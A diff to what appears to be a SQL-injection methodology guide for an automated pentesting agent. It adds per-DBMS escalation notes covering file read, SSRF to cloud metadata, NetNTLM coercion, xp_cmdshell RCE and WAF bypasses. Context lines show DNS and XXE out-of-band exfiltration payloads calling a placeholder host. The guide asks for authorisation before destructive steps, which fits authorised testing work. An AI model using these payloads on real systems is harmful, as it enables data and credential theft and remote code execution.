@@ -58,6 +58,22 @@ Run a function only one DBMS has (`connection_id()`→MySQL, `@@CONNECTIONS`→M
   `../../methodology/agent_tooling.md`). DNS: `load_file(concat('\\\\',version(),'.<oast>\\a'))`;
   Oracle XXE `extractvalue(xmltype(...http://...<oast>...))`. In `payloads/oob.txt`.
 
+## DBMS-specific techniques & escalation (SQLi → file read / SSRF / RCE)
+
+Once the back-end is known, its own quirks and **escalation primitives** matter — per-DBMS references:
+- **`dbms/mysql.md`** — functions, WAF bypasses (`innodb_table_stats`, `/**/`, FTS BOOLEAN-MODE oracle,
+  `updatexml` error-exfil), and **FILE priv → `LOAD_FILE` / `INTO DUMPFILE` UDF → SSRF/RCE**.
+- **`dbms/mssql.md`** — AD enumeration, `FOR JSON` one-shot dump, **SSRF to cloud metadata via a CLR
+  UDF**, UNC file-read / **NetNTLM coercion** (`xp_dirtree`, `OPENROWSET BULK`, DMFs), **`xp_cmdshell`
+  RCE**, and MSSQL WAF bypasses (stacked without `;`, `exec()` smuggling).
+- **`dbms/ms_access.md`** — TOP/LAST (no LIMIT), chaining-equals `Mid` exfil, filesystem inference,
+  and **remote-table UNC → NetNTLM theft / RCE** (CVE-2021-28455).
+
+**The escalation is the high-impact part:** a plain data-read SQLi often escalates to **local file
+read**, **SSRF** (reach cloud metadata / internal services), **NetNTLM theft** (relay/crack), or
+**RCE**. Always check the required privilege first (`secure_file_priv`, `fn_my_permissions`), prove it
+benignly, and get explicit go-ahead before anything destructive or before executing OS commands.
+
 ## 5. Automated exploitation → `sqlmap` (on the VPS)
 
 `sqlmap` is the agent-executable engine (installed on the VPS — heavy dumping fires many requests, so
@@ -147,6 +163,7 @@ Supporting files:
 - `payloads/insert_attacks.txt` — truncation, ON DUPLICATE KEY, 2-accounts, hex/dec exfil
 - `payloads/waf_bypass.txt` — no-space/no-comma/keyword/scientific-notation/routed bypasses
 - `payloads/oob.txt` — DNS / XXE out-of-band exfiltration
+- `dbms/mysql.md` · `dbms/mssql.md` · `dbms/ms_access.md` — per-DBMS techniques + escalation (file/SSRF/RCE)
 
 `sqli-agent` reads this file first, then `../../methodology/agent_tooling.md`. Heavy dumping / sqlmap
 runs on the VPS, low-and-slow.
